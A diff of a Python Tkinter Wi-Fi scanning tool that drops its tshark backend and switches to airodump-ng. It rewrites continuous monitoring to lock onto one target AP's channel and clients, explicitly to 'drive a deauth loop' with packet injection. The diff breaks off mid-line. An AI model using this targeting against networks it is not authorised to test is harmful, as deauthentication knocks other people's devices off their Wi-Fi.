@@ -71,7 +71,6 @@ class AdapterInfo:
     mac_address: str = ""
     phy: str = ""
     explanation: str = ""
-    fallback_backend: str = ""
 
     @property
     def can_scan(self) -> bool:
@@ -215,6 +214,8 @@ def save_station(station: WiFiStation, path: Path) -> None:
 
 
 # Configuration
+
+
 class ConfigurationError(ValueError):
     """Raised when the application configuration cannot be loaded."""
 
@@ -245,7 +246,6 @@ class AppConfig:
     window_width: int
     window_height: int
     preferred_monitor_interface: str
-    preferred_monitor_backend: str
     scan_timeout_seconds: int
     theme: str = "dark"
 
@@ -266,14 +266,6 @@ def load_config(path: str | Path) -> AppConfig:
     if not isinstance(raw, dict):
         raise ConfigurationError("The configuration root must be a JSON object.")
 
-    monitor_backend = _string(
-        raw, "preferred_monitor_backend", "auto"
-    ).lower()
-    if monitor_backend not in {"auto", "airodump-ng", "tshark"}:
-        raise ConfigurationError(
-            "'preferred_monitor_backend' must be 'auto', 'airodump-ng', or 'tshark'."
-        )
-
     return AppConfig(
         application_name=_string(raw, "application_name", "WiFi Lab") or "WiFi Lab",
         window_width=_integer(raw, "window_width", 800, 680, 1920),
@@ -281,7 +273,6 @@ def load_config(path: str | Path) -> AppConfig:
         preferred_monitor_interface=_string(
             raw, "preferred_monitor_interface", "wlan0mon"
         ),
-        preferred_monitor_backend=monitor_backend,
         scan_timeout_seconds=_integer(raw, "scan_timeout_seconds", 15, 3, 120),
         theme=_string(raw, "theme", "dark").lower(),
     )
@@ -297,12 +288,11 @@ _MONITOR_LINK_TYPES = {801, 802, 803}
 
 
 class AdapterManager:
-    """Find an existing monitor interface and a compatible passive scanner."""
+    """Find an existing monitor interface and confirm airodump-ng is available."""
 
     def __init__(
         self,
         preferred_interface: str = "wlan0mon",
-        preferred_monitor_backend: str = "auto",
         *,
         runner: CommandRunner = subprocess.run,
         command_exists: Callable[[str], str | None] = shutil.which,
@@ -310,7 +300,6 @@ class AdapterManager:
         logger: logging.Logger | None = None,
     ) -> None:
         self.preferred_interface = preferred_interface
-        self.preferred_monitor_backend = preferred_monitor_backend
         self._runner = runner
         self._command_exists = command_exists
         self._sys_class_net = sys_class_net
@@ -329,7 +318,6 @@ class AdapterManager:
             )
 
         enabled_interfaces = {name: self._is_enabled(name) for name in interfaces}
-        # A channel-hopping survey could retune an active sibling on the same radio.
         active_peer_phys = [
             phy for name, mode, phy, _ in interfaces.values()
             if mode != "monitor" and enabled_interfaces[name]
@@ -340,24 +328,19 @@ class AdapterManager:
             shared_radio = any(
                 not phy or not peer_phy or peer_phy == phy for peer_phy in active_peer_phys
             )
-            backends = self._choose_backends(shared_radio) if enabled else []
-            backend = backends[0] if backends else ""
+            backend = "airodump-ng" if enabled and self._command_exists("airodump-ng") else ""
             if not enabled:
                 explanation = f"{name} exists but is down. Enable it before scanning."
-            elif backend == "tshark":
-                explanation = f"{name} is ready for passive discovery on its current channel."
             elif backend:
-                explanation = f"{name} is ready for passive discovery with {backend}."
+                explanation = f"{name} is ready for passive discovery with airodump-ng."
             elif shared_radio:
                 explanation = (
                     f"{name} shares its radio with another active interface. "
-                    "Install tshark for a current-channel scan."
+                    "Install aircrack-ng (airodump-ng) for a current-channel scan."
                 )
-            elif self.preferred_monitor_backend == "tshark":
-                explanation = "Install tshark for a current-channel scan."
             else:
                 explanation = (
-                    f"{name} is in monitor mode. Install tshark or make airodump-ng available."
+                    f"{name} is in monitor mode. Install aircrack-ng for passive discovery."
                 )
             candidates.append(
                 AdapterInfo(
@@ -368,7 +351,6 @@ class AdapterManager:
                     mac_address=iw_mac or self._read_mac(name),
                     phy=phy,
                     explanation=explanation,
-                    fallback_backend=backends[1] if len(backends) > 1 else "",
                 )
             )
 
@@ -450,13 +432,6 @@ class AdapterManager:
             return (self._sys_class_net / name / "address").read_text().strip().upper()
         except OSError:
             return ""
-
-    def _choose_backends(self, shared_radio: bool) -> list[str]:
-        if shared_radio or self.preferred_monitor_backend == "tshark":
-            choices = ("tshark",)
-        else:
-            choices = ("airodump-ng", "tshark")
-        return [name for name in choices if self._command_exists(name)]
 
 
 def parse_iw_interfaces(output: str) -> list[tuple[str, str, str, str]]:
@@ -544,7 +519,6 @@ def ensure_monitor_interface(
     # 3a. airmon-ng path (creates a VIF, usually <base>mon).
     if shutil.which("airmon-ng"):
         try:
-            # Stop NetworkManager/wpa_supplicant from fighting us over the radio.
             subprocess.run(
                 ["airmon-ng", "check", "kill"],
                 capture_output=True, text=True, timeout=10, check=False,
@@ -557,7 +531,6 @@ def ensure_monitor_interface(
             logger.warning("airmon-ng failed to launch: %s", exc)
         else:
             if result.returncode == 0:
-                # Re-scan sysfs for the new VIF.
                 try:
                     for path in sys_class_net.iterdir():
                         if _type_of(path.name) in _MONITOR_LINK_TYPES:
@@ -605,6 +578,8 @@ def ensure_monitor_interface(
 
 
 # Wi-Fi scanning
+
+
 class ScannerError(RuntimeError):
     """A user-facing Wi-Fi discovery failure."""
 
@@ -613,7 +588,6 @@ class ScannerError(RuntimeError):
 class ScanReport:
     networks: list[WiFiNetwork]
     backend: str
-    fallback_from: str = ""
 
 
 class NetworkScanner:
@@ -628,155 +602,45 @@ class NetworkScanner:
         self._runner = runner
         self._logger = logger or logging.getLogger(__name__)
 
-    def scan_with_fallback(self, adapter: AdapterInfo) -> ScanReport:
-        try:
-            return ScanReport(self.scan(adapter), adapter.scan_backend)
-        except ScannerError as first_error:
-            if not adapter.fallback_backend:
-                raise
-            self._logger.info(
-                "Trying %s after scan failure: %s", adapter.fallback_backend, first_error
-            )
-            alternate = replace(
-                adapter, scan_backend=adapter.fallback_backend, fallback_backend=""
-            )
-            try:
-                return ScanReport(
-                    self.scan(alternate), alternate.scan_backend, adapter.scan_backend
-                )
-            except ScannerError as second_error:
-                raise ScannerError(f"{first_error} Fallback: {second_error}") from second_error
-
     def scan(self, adapter: AdapterInfo) -> list[WiFiNetwork]:
         if adapter.mode != "monitor":
-            raise ScannerError("Passive capture requires an existing monitor-mode interface.")
+            raise ScannerError(
+                "Passive capture requires an existing monitor-mode interface."
+            )
         if not adapter.can_scan:
             raise ScannerError(adapter.explanation or "The Wi-Fi adapter is not ready.")
         self._logger.info(
             "Starting scan on %s using %s", adapter.name, adapter.scan_backend
         )
-        if adapter.scan_backend == "tshark":
-            networks = self._scan_tshark(adapter.name)
-        elif adapter.scan_backend == "airodump-ng":
-            networks = self._scan_airodump(adapter.name)
-        else:
-            raise ScannerError(f"Unsupported scan backend: {adapter.scan_backend}")
+        networks = self._scan_airodump(adapter.name)
         result = deduplicate_networks(networks)
         self._logger.info("Scan completed with %d unique access points", len(result))
         return result
 
-    def scan_stations_with_fallback(self, adapter: AdapterInfo) -> ScanReport:
-        try:
-            return ScanReport(
-                self._scan_stations(adapter), adapter.scan_backend, ""
-            )
-        except ScannerError as first_error:
-            if not adapter.fallback_backend:
-                raise
-            self._logger.info(
-                "Trying %s after station scan failure: %s",
-                adapter.fallback_backend,
-                first_error,
-            )
-            alternate = replace(
-                adapter, scan_backend=adapter.fallback_backend, fallback_backend=""
-            )
-            try:
-                return ScanReport(
-                    self._scan_stations(alternate),
-                    alternate.scan_backend,
-                    adapter.scan_backend,
-                )
-            except ScannerError as second_error:
-                raise ScannerError(
-                    f"{first_error} Fallback: {second_error}"
-                ) from second_error
-
     def scan_stations(self, adapter: AdapterInfo) -> list[WiFiStation]:
         if adapter.mode != "monitor":
-            raise ScannerError("Passive capture requires an existing monitor-mode interface.")
+            raise ScannerError(
+                "Passive capture requires an existing monitor-mode interface."
+            )
         if not adapter.can_scan:
             raise ScannerError(adapter.explanation or "The Wi-Fi adapter is not ready.")
-        self._logger.info(
-            "Starting station scan on %s using %s", adapter.name, adapter.scan_backend
-        )
-        if adapter.scan_backend == "tshark":
-            stations = self._stations_tshark(adapter.name)
-        elif adapter.scan_backend == "airodump-ng":
-            stations = self._stations_airodump(adapter.name)
-        else:
-            raise ScannerError(f"Unsupported scan backend: {adapter.scan_backend}")
+        self._logger.info("Starting station scan on %s", adapter.name)
+        stations = self._stations_airodump(adapter.name)
         result = deduplicate_stations(stations)
-        self._logger.info("Station scan completed with %d unique stations", len(result))
+        self._logger.info(
+            "Station scan completed with %d unique stations", len(result)
+        )
         return result
-
-    # Internal alias used by the UI when the effective backend is already known.
-    def _scan_stations(self, adapter: AdapterInfo) -> list[WiFiStation]:
-        return self.scan_stations(adapter)
-
-    def _scan_tshark(self, interface: str) -> list[WiFiNetwork]:
-        command = [
-            "tshark",
-            "-n",
-            "-i",
-            interface,
-            "-a",
-            f"duration:{self.timeout_seconds}",
-            "-f",
-            "type mgt subtype beacon",
-            "-T",
-            "fields",
-            "-E",
-            "separator=/t",
-            "-E",
-            "quote=d",
-            "-E",
-            "occurrence=a",
-            "-E",
-            "aggregator=,",
-            "-e",
-            "frame.time_epoch",
-            "-e",
-            "wlan.bssid",
-            "-e",
-            "wlan.ssid",
-            "-e",
-            "wlan.ds.current_channel",
-            "-e",
-            "radiotap.channel.freq",
-            "-e",
-            "radiotap.dbm_antsignal",
-            "-e",
-            "wlan.fixed.capabilities.privacy",
-            "-e",
-            "wlan.rsn.version",
-            "-e",
-            "wlan.rsn.akms.type",
-        ]
-        result = self._run(command, timeout=self.timeout_seconds + 8)
-        if result.returncode != 0:
-            detail = _safe_error(result.stderr)
-            reason = result.stderr.casefold()
-            if "permission" in reason or "operation not permitted" in reason:
-                detail += (
-                    " Check your desktop user's Wireshark capture permissions."
-                )
-            raise ScannerError(f"Passive monitor scan failed. {detail}")
-        return parse_tshark_output(result.stdout)
 
     def _scan_airodump(self, interface: str) -> list[WiFiNetwork]:
         with tempfile.TemporaryDirectory(prefix="wifi-lab-") as directory:
             prefix = Path(directory) / "scan"
             command = [
                 "airodump-ng",
-                "--write",
-                str(prefix),
-                "--output-format",
-                "csv",
-                "--band",
-                "abg",
-                "--write-interval",
-                "1",
+                "--write", str(prefix),
+                "--output-format", "csv",
+                "--band", "abg",
+                "--write-interval", "1",
                 interface,
             ]
             duration_reached = False
@@ -793,8 +657,6 @@ class NetworkScanner:
                     _, stderr = process.communicate(timeout=self.timeout_seconds)
                 except subprocess.TimeoutExpired:
                     duration_reached = True
-                    # The passive channel hopper can fork a helper. Signal only
-                    # the process group started for this scan.
                     with suppress(ProcessLookupError):
                         os.killpg(process.pid, signal.SIGINT)
                     try:
@@ -804,7 +666,9 @@ class NetworkScanner:
                             os.killpg(process.pid, signal.SIGKILL)
                         _, stderr = process.communicate(timeout=2)
             except (OSError, subprocess.SubprocessError) as exc:
-                raise ScannerError(f"Could not start passive monitor scan: {exc}") from exc
+                raise ScannerError(
+                    f"Could not start passive monitor scan: {exc}"
+                ) from exc
 
             csv_files = sorted(Path(directory).glob("scan-*.csv"))
             if not csv_files or (not duration_reached and process.returncode != 0):
@@ -813,70 +677,24 @@ class NetworkScanner:
                     detail += " Check capture permissions for your desktop user."
                 raise ScannerError(f"Channel-hopping monitor scan failed. {detail}")
             try:
-                content = csv_files[-1].read_text(encoding="utf-8", errors="replace")
-            except OSError as exc:
-                raise ScannerError(f"Could not read passive scan results: {exc}") from exc
-            return parse_airodump_csv(content)
-
-    def _stations_tshark(self, interface: str) -> list[WiFiStation]:
-        # Capture management frames (probe/assoc/auth) from stations, keyed on
-        # wlan.sa. Management-only is quieter than including data frames.
-        command = [
-            "tshark",
-            "-n",
-            "-i",
-            interface,
-            "-a",
-            f"duration:{self.timeout_seconds}",
-            "-f",
-            "type mgt",
-            "-T",
-            "fields",
-            "-E",
-            "separator=/t",
-            "-E",
-            "quote=d",
-            "-E",
-            "occurrence=a",
-            "-E",
-            "aggregator=,",
-            "-e",
-            "frame.time_epoch",
-            "-e",
-            "wlan.sa",
-            "-e",
-            "wlan.bssid",
-            "-e",
-            "wlan.ds.current_channel",
-            "-e",
-            "radiotap.channel.freq",
-            "-e",
-            "radiotap.dbm_antsignal",
-        ]
-        result = self._run(command, timeout=self.timeout_seconds + 8)
-        if result.returncode != 0:
-            detail = _safe_error(result.stderr)
-            reason = result.stderr.casefold()
-            if "permission" in reason or "operation not permitted" in reason:
-                detail += (
-                    " Check your desktop user's Wireshark capture permissions."
+                content = csv_files[-1].read_text(
+                    encoding="utf-8", errors="replace"
                 )
-            raise ScannerError(f"Passive station scan failed. {detail}")
-        return parse_tshark_stations(result.stdout)
+            except OSError as exc:
+                raise ScannerError(
+                    f"Could not read passive scan results: {exc}"
+                ) from exc
+            return parse_airodump_csv(content)
 
     def _stations_airodump(self, interface: str) -> list[WiFiStation]:
         with tempfile.TemporaryDirectory(prefix="wifi-lab-") as directory:
             prefix = Path(directory) / "scan"
             command = [
                 "airodump-ng",
-                "--write",
-                str(prefix),
-                "--output-format",
-                "csv",
-                "--band",
-                "abg",
-                "--write-interval",
-                "1",
+                "--write", str(prefix),
+                "--output-format", "csv",
+                "--band", "abg",
+                "--write-interval", "1",
                 interface,
             ]
             duration_reached = False
@@ -902,7 +720,9 @@ class NetworkScanner:
                             os.killpg(process.pid, signal.SIGKILL)
                         _, stderr = process.communicate(timeout=2)
             except (OSError, subprocess.SubprocessError) as exc:
-                raise ScannerError(f"Could not start passive monitor scan: {exc}") from exc
+                raise ScannerError(
+                    f"Could not start passive monitor scan: {exc}"
+                ) from exc
 
             csv_files = sorted(Path(directory).glob("scan-*.csv"))
             if not csv_files or (not duration_reached and process.returncode != 0):
@@ -911,30 +731,14 @@ class NetworkScanner:
                     detail += " Check capture permissions for your desktop user."
                 raise ScannerError(f"Channel-hopping station scan failed. {detail}")
             try:
-                content = csv_files[-1].read_text(encoding="utf-8", errors="replace")
+                content = csv_files[-1].read_text(
+                    encoding="utf-8", errors="replace"
+                )
             except OSError as exc:
                 raise ScannerError(
                     f"Could not read passive station results: {exc}"
                 ) from exc
             return parse_airodump_stations(content)
-
-    def _run(
-        self, command: list[str], *, timeout: int
-    ) -> subprocess.CompletedProcess[str]:
-        try:
-            return self._runner(
-                command,
-                capture_output=True,
-                text=True,
-                timeout=timeout,
-                check=False,
-            )
-        except subprocess.TimeoutExpired as exc:
-            raise ScannerError(
-                f"The scan did not finish within {self.timeout_seconds} seconds."
-            ) from exc
-        except OSError as exc:
-            raise ScannerError(f"Could not run {command[0]}: {exc}") from exc
 
     # ------------------------------------------------------------------
     # Continuous station streaming (used after an AP has been selected).
@@ -943,21 +747,20 @@ class NetworkScanner:
         self,
         adapter: AdapterInfo,
         target_bssid: str,
+        target_channel: int,
         on_station: Callable[[WiFiStation], None],
         stop_event: threading.Event,
     ) -> None:
-        """Run a long-lived tshark capture and call ``on_station`` for each
-        observed frame whose ``wlan.bssid`` matches ``target_bssid``.
+        """Run a long-lived airodump-ng targeting one BSSID and poll its CSV.
 
-        Unlike ``scan_stations`` this does **not** deduplicate — every frame
-        produces a callback. Returns when ``stop_event`` is set or tshark exits.
+        airodump-ng rewrites its CSV every ``--write-interval`` seconds. We
+        read the station section each tick and call ``on_station`` once per
+        station per tick, filtered to the target BSSID. This is not
+        per-frame (airodump-ng doesn't expose frames), but at 1 Hz it is
+        more than enough to drive a deauth loop.
 
-        The capture filter is ``wlan addr3 <target>``, which matches every
-        frame addressed to or from the AP's BSSID — including data frames
-        from idle-but-associated stations. This is wider than the one-shot
-        station scan (which uses ``type mgt``) precisely because continuous
-        presence tracking needs to see null-data and QoS-null frames that
-        idle clients use as keepalives.
+        ``-c <channel>`` disables channel hopping, so capture and injection
+        stay on the same channel as the AP.
         """
 
         if adapter.mode != "monitor":
@@ -967,223 +770,115 @@ class NetworkScanner:
         target = normalize_bssid(target_bssid)
         if not target:
             raise ScannerError("Continuous monitoring needs a valid target BSSID.")
-        if not shutil.which("tshark"):
+        if not shutil.which("airodump-ng"):
             raise ScannerError(
-                "Continuous per-station monitoring requires tshark. "
-                "Install tshark or use a non-streaming scan."
+                "Continuous station monitoring requires airodump-ng. "
+                "Install aircrack-ng."
             )
 
-        # No -a duration: we run until stop_event is set. -l keeps stdout
-        # line-buffered so we see frames as they arrive.
-        command = [
-            "tshark",
-            "-n",
-            "-l",
-            "-i",
-            adapter.name,
-            "-f",
-            f"wlan addr3 {target}",
-            "-T",
-            "fields",
-            "-E",
-            "separator=/t",
-            "-E",
-            "quote=d",
-            "-E",
-            "occurrence=a",
-            "-E",
-            "aggregator=,",
-            "-e",
-            "frame.time_epoch",
-            "-e",
-            "wlan.sa",
-            "-e",
-            "wlan.bssid",
-            "-e",
-            "wlan.ds.current_channel",
-            "-e",
-            "radiotap.channel.freq",
-            "-e",
-            "radiotap.dbm_antsignal",
-        ]
-        self._logger.info(
-            "Starting continuous station stream on %s for %s",
-            adapter.name,
-            target,
-        )
-        process: subprocess.Popen[str] | None = None
-        try:
-            process = subprocess.Popen(
-                command,
-                stdin=subprocess.DEVNULL,
-                stdout=subprocess.PIPE,
-                stderr=subprocess.PIPE,
-                text=True,
-                bufsize=1,  # line-buffered
-                start_new_session=True,
+        with tempfile.TemporaryDirectory(prefix="wifi-lab-stream-") as directory:
+            prefix = Path(directory) / "stream"
+            command = [
+                "airodump-ng",
+                "--write", str(prefix),
+                "--output-format", "csv",
+                "--write-interval", "1",
+                "--bssid", target,
+            ]
+            if target_channel:
+                command += ["-c", str(target_channel)]
+            command += ["--band", "abg", adapter.name]
+
+            self._logger.info(
+                "Starting continuous station stream on %s for %s (ch %s)",
+                adapter.name, target, target_channel or "?",
             )
-            assert process.stdout is not None
-            for line in process.stdout:
-                if stop_event.is_set():
-                    break
-                row = parse_tshark_station_row(line)
-                if row is None:
-                    continue
-                # Only report frames whose associated AP is our target.
-                if row.bssid != target:
-                    continue
-                try:
-                    on_station(row)
-                except Exception:  # never let a user hook kill the stream
-                    self._logger.exception(
-                        "on_station callback failed for %s", row.mac
-                    )
-        except OSError as exc:
-            raise ScannerError(
-                f"Could not start continuous tshark capture: {exc}"
-            ) from exc
-        finally:
-            if process is not None and process.poll() is None:
-                with suppress(ProcessLookupError):
-                    os.killpg(process.pid, signal.SIGINT)
-                try:
-                    process.wait(timeout=3)
-                except subprocess.TimeoutExpired:
+            process: subprocess.Popen[str] | None = None
+            try:
+                process = subprocess.Popen(
+                    command,
+                    stdin=subprocess.DEVNULL,
+                    stdout=subprocess.DEVNULL,
+                    stderr=subprocess.PIPE,
+                    text=True,
+                    start_new_session=True,
+                )
+                # Wait for airodump-ng to create the CSV.
+                csv_path: Path | None = None
+                deadline = time.time() + 15
+                while time.time() < deadline and not stop_event.is_set():
+                    if process.poll() is not None:
+                        stderr = process.stderr.read() if process.stderr else ""
+                        raise ScannerError(
+                            f"airodump-ng exited: {_safe_error(stderr)}"
+                        )
+                    matches = sorted(Path(directory).glob("stream-*.csv"))
+                    if matches:
+                        csv_path = matches[-1]
+                        break
+                    time.sleep(0.2)
+                if csv_path is None:
+                    raise ScannerError("airodump-ng did not create a CSV file.")
+
+                last_emit: dict[str, float] = {}
+                # Tick at ~1 Hz. airodump rewrites every second, so we don't
+                # need to spin faster than that.
+                while not stop_event.is_set():
+                    if process.poll() is not None:
+                        stderr = process.stderr.read() if process.stderr else ""
+                        raise ScannerError(
+                            f"airodump-ng exited: {_safe_error(stderr)}"
+                        )
+                    try:
+                        content = csv_path.read_text(
+                            encoding="utf-8", errors="replace"
+                        )
+                    except OSError:
+                        time.sleep(0.5)
+                        continue
+
+                    stations = parse_airodump_stations(content)
+                    now = time.time()
+                    for station in stations:
+                        if station.bssid != target:
+                            continue
+                        # Re-emit a given station at most once per second, so
+                        # we don't spam on every poll.
+                        if now - last_emit.get(station.mac, 0.0) < 0.9:
+                            continue
+                        last_emit[station.mac] = now
+                        try:
+                            on_station(station)
+                        except Exception:
+                            self._logger.exception(
+                                "on_station callback failed for %s", station.mac
+                            )
+                    time.sleep(0.5)
+            except OSError as exc:
+                raise ScannerError(
+                    f"Could not start continuous airodump-ng capture: {exc}"
+                ) from exc
+            finally:
+                if process is not None and process.poll() is None:
                     with suppress(ProcessLookupError):
-                        os.killpg(process.pid, signal.SIGKILL)
-                    with suppress(subprocess.TimeoutExpired):
-                        process.wait(timeout=2)
-            self._logger.info("Continuous station stream stopped for %s", target)
+                        os.killpg(process.pid, signal.SIGINT)
+                    try:
+                        process.wait(timeout=3)
+                    except subprocess.TimeoutExpired:
+                        with suppress(ProcessLookupError):
+                            os.killpg(process.pid, signal.SIGKILL)
+                        with suppress(subprocess.TimeoutExpired):
+                            process.wait(timeout=2)
+                self._logger.info(
+                    "Continuous station stream stopped for %s", target
+                )
 
 
 def _safe_error(stderr: str) -> str:
     lines = [line.strip() for line in stderr.splitlines() if line.strip()]
     if not lines:
         return "Check that the interface is enabled and available."
-    # Tool diagnostics can be extremely long; the UI only needs the final reason.
     return lines[-1][:300]
-
-
-def parse_tshark_output(output: str) -> list[WiFiNetwork]:
-    networks: list[WiFiNetwork] = []
-    reader = csv.reader(io.StringIO(output), delimiter="\t", quotechar='"')
-    for row in reader:
-        if len(row) < 9:
-            continue
-        (
-            timestamp_text,
-            bssid,
-            ssid,
-            channel_text,
-            frequency_text,
-            signal_text,
-            privacy_text,
-            rsn_text,
-            akm_text,
-        ) = row[:9]
-        normalized = normalize_bssid(bssid)
-        if not normalized:
-            continue
-        signal_dbm = _first_int(signal_text, default=-100)
-        channel = _to_int(channel_text) or frequency_to_channel(
-            _to_int(frequency_text)
-        )
-        security = _monitor_security(privacy_text, rsn_text, akm_text)
-        timestamp = _to_float(timestamp_text, time.time())
-        networks.append(
-            WiFiNetwork(
-                ssid=_decode_tshark_ssid(ssid),
-                bssid=normalized,
-                channel=channel,
-                signal_strength=dbm_to_percent(signal_dbm),
-                security=security,
-                last_seen=timestamp,
-                signal_dbm=signal_dbm,
-            )
-        )
-    return networks
-
-
-def parse_tshark_station_row(line: str) -> WiFiStation | None:
-    """Parse a single line of tshark fields output into a WiFiStation.
-
-    Returns None for blank/header/malformed lines. Unlike the batch
-    ``parse_tshark_stations`` this is safe to call per line for streaming.
-    """
-
-    line = line.rstrip("\r\n")
-    if not line or line.startswith("Running as user") or line.startswith("Capturing on"):
-        return None
-    try:
-        row = next(csv.reader(io.StringIO(line), delimiter="\t", quotechar='"'))
-    except (StopIteration, csv.Error):
-        return None
-    if len(row) < 6:
-        return None
-    (
-        _timestamp_text,
-        sa,
-        bssid,
-        channel_text,
-        frequency_text,
-        signal_text,
-    ) = row[:6]
-    mac = normalize_bssid(sa)
-    if not mac or mac == "FF:FF:FF:FF:FF:FF":
-        return None
-    bssid_norm = normalize_bssid(bssid)
-    if bssid_norm and mac == bssid_norm:
-        return None
-    signal_dbm = _first_int(signal_text, default=-100)
-    channel = _to_int(channel_text) or frequency_to_channel(
-        _to_int(frequency_text)
-    )
-    return WiFiStation.now(
-        mac=mac,
-        bssid=bssid_norm,
-        channel=channel,
-        signal_strength=dbm_to_percent(signal_dbm),
-        signal_dbm=signal_dbm,
-        randomized=is_locally_administered(mac),
-    )
-
-
-def parse_tshark_stations(output: str) -> list[WiFiStation]:
-    stations: list[WiFiStation] = []
-    reader = csv.reader(io.StringIO(output), delimiter="\t", quotechar='"')
-    for row in reader:
-        if len(row) < 6:
-            continue
-        (
-            _timestamp_text,
-            sa,
-            bssid,
-            channel_text,
-            frequency_text,
-            signal_text,
-        ) = row[:6]
-        mac = normalize_bssid(sa)
-        if not mac or mac == "FF:FF:FF:FF:FF:FF":
-            continue
-        bssid_norm = normalize_bssid(bssid)
-        # Skip frames transmitted by the AP itself.
-        if bssid_norm and mac == bssid_norm:
-            continue
-        signal_dbm = _first_int(signal_text, default=-100)
-        channel = _to_int(channel_text) or frequency_to_channel(
-            _to_int(frequency_text)
-        )
-        stations.append(
-            WiFiStation.now(
-                mac=mac,
-                bssid=bssid_norm,
-                channel=channel,
-                signal_strength=dbm_to_percent(signal_dbm),
-                signal_dbm=signal_dbm,
-                randomized=is_locally_administered(mac),
-            )
-        )
-    return stations
 
 
 def parse_airodump_csv(output: str) -> list[WiFiNetwork]:
@@ -1248,7 +943,7 @@ def parse_airodump_stations(output: str) -> list[WiFiStation]:
             WiFiStation.now(
                 mac=mac,
                 bssid=normalize_bssid(stripped[5]),
-                channel=0,
+                channel=0,  # airodump's station CSV has no channel column
                 signal_strength=dbm_to_percent(signal_dbm),
                 signal_dbm=signal_dbm,
                 randomized=is_locally_administered(mac),
@@ -1300,61 +995,11 @@ def _valid_dbm(dbm: int) -> int:
     return dbm if -100 <= dbm <= -10 else -100
 
 
-def frequency_to_channel(frequency: int) -> int:
-    if frequency == 2484:
-        return 14
-    if 2412 <= frequency <= 2472:
-        return (frequency - 2407) // 5
-    if 5000 <= frequency <= 5895:
-        return (frequency - 5000) // 5
-    if 5955 <= frequency <= 7115:
-        return (frequency - 5950) // 5
-    return 0
-
-
-def _monitor_security(privacy: str, rsn: str, akm: str) -> str:
-    akm_values = {value.strip() for value in re.split(r"[,;]", akm) if value.strip()}
-    if "18" in akm_values:
-        return "Enhanced Open"
-    if "8" in akm_values or "9" in akm_values:
-        return "WPA2/WPA3" if akm_values.intersection({"2", "6"}) else "WPA3"
-    if rsn.strip():
-        return "WPA2"
-    if privacy.strip().lower() in {"1", "true", "yes", "set"}:
-        return "WEP"
-    return "Open"
-
-
-def _decode_tshark_ssid(value: str) -> str:
-    # The wlan.ssid byte field is printed as hex by TShark's fields output.
-    first = value.split(",", 1)[0]
-    if first in {"<none>", "<MISSING>"}:
-        return ""
-    try:
-        data = bytes.fromhex(first)
-    except ValueError:
-        return first
-    return data.decode("utf-8", errors="replace").strip("\x00")
-
-
-def _first_int(value: str, default: int = 0) -> int:
-    match = re.search(r"-?\d+", value)
-    return int(match.group(0)) if match else default
-
-
 def _to_int(value: object, default: int = 0) -> int:
     try:
         return int(float(str(value).strip()))
     except (TypeError, ValueError):
         return default
-
-
-def _to_float(value: object, default: float = 0.0) -> float:
-    try:
-        number = float(str(value).strip())
-    except (TypeError, ValueError):
-        return default
-    return number if math.isfinite(number) else default
 
 
 # Tkinter interface
@@ -1372,7 +1017,6 @@ class MainWindow:
         self._logger = logger
         self._adapter_manager = AdapterManager(
             config.preferred_monitor_interface,
-            config.preferred_monitor_backend,
             logger=logger,
         )
         self._scanner = NetworkScanner(config.scan_timeout_seconds, logger=logger)
@@ -1398,8 +1042,6 @@ class MainWindow:
         self._hook_procs: dict[str, subprocess.Popen[bytes]] = {}
 
         root.title(config.application_name)
-        # Leave room for the window decorations and desktop panels. The
-        # scrollable layout also fits screens shorter than the content.
         width = min(config.window_width, max(1, root.winfo_screenwidth() - 24))
         height = min(config.window_height, max(1, root.winfo_screenheight() - 72))
         root.geometry(f"{width}x{height}")
@@ -1432,7 +1074,9 @@ class MainWindow:
             background=[("active", "#374151")],
             foreground=[("disabled", "#9ca3af")],
         )
-        style.configure("Treeview", background=panel, fieldbackground=panel, foreground=text)
+        style.configure(
+            "Treeview", background=panel, fieldbackground=panel, foreground=text
+        )
         style.configure("Treeview.Heading", background="#374151", foreground=text)
         style.map("Treeview", background=[("selected", "#1d4ed8")])
 
@@ -1477,9 +1121,11 @@ class MainWindow:
             is_name = name == "network"
             self._table.column(
                 name, width=width, minwidth=1, stretch=is_name,
-                anchor="w" if is_name else "center"
+                anchor="w" if is_name else "center",
             )
-        self._table_scroll = ttk.Scrollbar(table, orient="vertical", command=self._table.yview)
+        self._table_scroll = ttk.Scrollbar(
+            table, orient="vertical", command=self._table.yview
+        )
         self._table.configure(yscrollcommand=self._table_scroll.set)
         self._table_scroll.pack(side="right", fill="y")
         self._table.pack(side="left", fill="both", expand=True)
@@ -1492,7 +1138,6 @@ class MainWindow:
         self._save_button = ttk.Button(frame, text="Save", command=self._save)
         self._save_button.pack(anchor="e", pady=(3, 6))
 
-        # Stations section
         ttk.Label(
             frame,
             text="Stations (client devices)",
@@ -1534,7 +1179,6 @@ class MainWindow:
         )
         self._log_new_button.pack(anchor="e", pady=(3, 6))
 
-        # Continuous-monitoring status line.
         self._monitor_label = ttk.Label(
             frame, text="Not monitoring. Select an AP to start continuous tracking."
         )
@@ -1641,22 +1285,18 @@ class MainWindow:
 
         self._run(self._adapter_manager.detect, done)
 
-    def _show_adapter(self, adapter: AdapterInfo, backend: str = "") -> None:
+    def _show_adapter(self, adapter: AdapterInfo) -> None:
         if not adapter.can_scan:
             self._adapter_label.configure(text=adapter.status_title)
             return
-        backend = backend or adapter.scan_backend
-        scan_kind = {
-            "airodump-ng": "Monitor · channel hopping",
-            "tshark": "Monitor · current channel",
-        }[backend]
-        self._adapter_label.configure(text=f"{adapter.name} · {scan_kind}")
+        self._adapter_label.configure(
+            text=f"{adapter.name} · Monitor · channel hopping (airodump-ng)"
+        )
 
     def _scan(self) -> None:
         if self._busy or self._closing:
             return
 
-        # A fresh scan replaces any current monitoring session.
         self._stop_target_monitor(quiet=True)
 
         self._networks.clear()
@@ -1667,33 +1307,32 @@ class MainWindow:
         self._status("Scanning passively for networks and stations…")
 
         def discover() -> tuple[
-            AdapterInfo, ScanReport | None, list[WiFiStation], str
+            AdapterInfo, list[WiFiNetwork] | None, list[WiFiStation], str
         ]:
             adapter = self._adapter_manager.detect()
             if not adapter.can_scan:
                 return adapter, None, [], adapter.explanation
             try:
-                report = self._scanner.scan_with_fallback(adapter)
+                networks = self._scanner.scan(adapter)
             except ScannerError as exc:
                 return adapter, None, [], str(exc)
-            alternate = replace(
-                adapter, scan_backend=report.backend, fallback_backend=""
-            )
             try:
-                stations = self._scanner.scan_stations(alternate)
+                stations = self._scanner.scan_stations(adapter)
             except ScannerError as exc:
-                return adapter, report, [], f"Networks OK, stations failed: {exc}"
-            return adapter, report, stations, ""
+                return adapter, networks, [], f"Networks OK, stations failed: {exc}"
+            return adapter, networks, stations, ""
 
         def done(
-            result: tuple[AdapterInfo, ScanReport | None, list[WiFiStation], str]
+            result: tuple[
